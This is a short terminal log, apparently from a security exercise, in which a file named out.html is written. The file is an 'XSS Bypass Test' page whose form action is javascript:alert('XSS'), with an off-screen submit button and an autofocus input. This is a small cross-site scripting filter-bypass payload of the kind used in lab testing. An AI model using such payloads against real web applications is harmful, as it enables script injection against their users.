@@ -1,0 +1,22 @@
+New Terminal Output:
+
+root@bd9f6b5d4ed8:/app# cat > /app/out.html << 'EOF'
+> <!DOCTYPE html>
+> <html>
+> <head>
+>     <title>XSS Bypass Test</title>
+>     <style>
+>         @keyframes x { from { opacity: 1; } to { opacity: 0; } }
+>         body { animation: x 1s; }
+>     </style>
+> </head>
+> <body>
+>     <h1>Testing XSS Bypass</h1>
+>     <form action="javascript:alert('XSS')" method="post">
+>         <input type="submit" value="Auto Submit" style="position:absolute;left:-9999px;">
+>         <input type="text" autofocus required pattern=".*" value="test">
+>     </form>
+> </body>
+> </html>
+> EOF
+root@bd9f6b5d4ed8:/app#
